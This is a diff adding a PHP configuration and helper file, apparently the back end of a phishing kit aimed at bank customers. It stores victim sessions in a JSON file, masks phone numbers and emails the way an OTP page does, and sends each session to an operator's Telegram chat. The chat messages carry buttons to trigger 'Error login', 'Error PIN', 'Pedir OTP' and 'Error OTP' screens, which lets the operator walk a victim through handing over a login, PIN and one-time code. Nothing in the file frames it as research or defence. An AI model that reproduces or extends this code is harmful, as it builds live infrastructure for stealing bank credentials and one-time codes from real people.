@@ -1,0 +1,113 @@
+<?php
+// Configuración general del bot de Telegram y rutas de sesión
+define('TELEGRAM_BOT_TOKEN', 'TU_BOT_TOKEN_AQUI');
+define('TELEGRAM_CHAT_ID', 'TU_CHAT_ID_AQUI');
+
+// Tiempo en milisegundos para la vista de aprobación con confeti (4.5 segundos)
+define('CONFETTI_DURATION_MS', 4500);
+
+// Máscaras por defecto si no se especifica un valor personalizado
+define('DEFAULT_PHONE_MASK', '+58 *** *** 8967');
+define('DEFAULT_EMAIL_MASK', 'je***@gmail.com');
+
+define('DATA_DIR', __DIR__ . '/data');
+define('SESSIONS_FILE', DATA_DIR . '/sessions.json');
+
+if (!is_dir(DATA_DIR)) {
+    mkdir(DATA_DIR, 0775, true);
+}
+if (!file_exists(SESSIONS_FILE)) {
+    file_put_contents(SESSIONS_FILE, json_encode([], JSON_PRETTY_PRINT | JSON_UNESCAPED_UNICODE));
+}
+
+function mask_email_value(string $email): string {
+    $email = trim($email);
+    if (!str_contains($email, '@')) {
+        return DEFAULT_EMAIL_MASK;
+    }
+    [$local, $domain] = explode('@', $email, 2);
+    $prefix = mb_substr($local, 0, 2);
+    return ($prefix !== '' ? $prefix : 'us') . '***@' . $domain;
+}
+
+function mask_phone_value(string $phone): string {
+    $digits = preg_replace('/\D+/', '', $phone);
+    if ($digits === '' || strlen($digits) < 4) {
+        return DEFAULT_PHONE_MASK;
+    }
+    $last4 = substr($digits, -4);
+    if (str_starts_with($digits, '58')) {
+        return '+58 *** *** ' . $last4;
+    }
+    return '*** *** ' . $last4;
+}
+
+function load_sessions(): array {
+    $raw = @file_get_contents(SESSIONS_FILE);
+    $data = json_decode($raw ?: '[]', true);
+    return is_array($data) ? $data : [];
+}
+
+function save_sessions(array $sessions): void {
+    file_put_contents(
+        SESSIONS_FILE,
+        json_encode($sessions, JSON_PRETTY_PRINT | JSON_UNESCAPED_UNICODE),
+        LOCK_EX
+    );
+}
+
+function telegram_request(string $method, array $payload): array {
+    $url = 'https://api.telegram.org/bot' . TELEGRAM_BOT_TOKEN . '/' . $method;
+    $ch = curl_init($url);
+    curl_setopt_array($ch, [
+        CURLOPT_POST => true,
+        CURLOPT_POSTFIELDS => json_encode($payload),
+        CURLOPT_HTTPHEADER => ['Content-Type: application/json'],
+        CURLOPT_RETURNTRANSFER => true,
+        CURLOPT_TIMEOUT => 15,
+    ]);
+    $response = curl_exec($ch);
+    $error = curl_error($ch);
+    curl_close($ch);
+
+    if ($error || !$response) {
+        return ['ok' => false, 'error' => $error ?: 'Sin respuesta de Telegram'];
+    }
+    return json_decode($response, true) ?: ['ok' => false, 'error' => 'JSON inválido'];
+}
+
+function send_session_control_message(string $sessionId, string $text, ?int $messageId = null): void {
+    $keyboard = [
+        'inline_keyboard' => [
+            [
+                ['text' => 'Error login', 'callback_data' => 'action:error_login:' . $sessionId],
+                ['text' => 'Error PIN', 'callback_data' => 'action:error_pin:' . $sessionId],
+            ],
+            [
+                ['text' => 'Pedir OTP', 'callback_data' => 'action:pedir_otp:' . $sessionId],
+                ['text' => 'Error OTP', 'callback_data' => 'action:error_otp:' . $sessionId],
+            ],
+        ],
+    ];
+
+    $payload = [
+        'chat_id' => TELEGRAM_CHAT_ID,
+        'text' => $text,
+        'parse_mode' => 'HTML',
+        'reply_markup' => $keyboard,
+    ];
+
+    if ($messageId !== null) {
+        $payload['message_id'] = $messageId;
+        telegram_request('editMessageText', $payload);
+    } else {
+        $res = telegram_request('sendMessage', $payload);
+        if (!empty($res['ok']) && !empty($res['result']['message_id'])) {
+            $sessions = load_sessions();
+            if (isset($sessions[$sessionId])) {
+                $sessions[$sessionId]['telegram_message_id'] = (int) $res['result']['message_id'];
+                save_sessions($sessions);
+            }
+        }
+    }
+}
